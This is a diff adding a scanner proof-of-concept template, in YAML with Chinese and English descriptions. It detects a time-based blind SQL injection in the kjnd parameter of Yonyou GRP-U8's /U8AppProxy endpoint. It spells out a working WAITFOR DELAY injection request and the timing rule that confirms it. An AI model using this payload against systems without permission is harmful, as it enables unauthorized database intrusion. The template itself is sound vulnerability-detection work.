@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3134
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /U8AppProxy?gnid=notify&id=new&kjnd=1
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /U8AppProxy?gnid=notify&id=new&kjnd=1%27%3BWAITFOR%20DELAY%200%3A0%3A5%27--
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - time-based
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友 GRP-U8 kjnd 存在 sql 注入
+    Description: |-
+      用友GRP-U8是用友软件推出的一款企业级管理软件套件，旨在帮助企业实现全面的数字化管理和业务优化。用友GRP-U8 kjnd参数对用户传入的参数未进行有效的过滤，直接拼接到SQL查询语句中，导致SQL注入漏洞。攻击者通过该漏洞可以获取数据库敏感信息。
+      基线时间盲注：基线步将延时表达式替换为 0 实测耗时；注入步延时 5 秒；注入趟耗时 ≥ 基线 + 4000ms 即判定。只做延时探测不取数。 依据：原文sqlmap截图：kjnd参数为MSSQL/Sybase stacked queries (comment)，payload kjnd=1';WAITFOR DELAY '0:0:5'--，DBMS Microsoft SQL Server 2008。第1步基线、第2步延时注入。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: app.name="用友GRP-U8 OA" - 特征
+  en:
+    Name: Yonyou SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: the baseline step replaces the delay expression with 0; the probe step delays 5 s; >= baseline + 4000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/dzv5wwcrlwpbx7qv
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
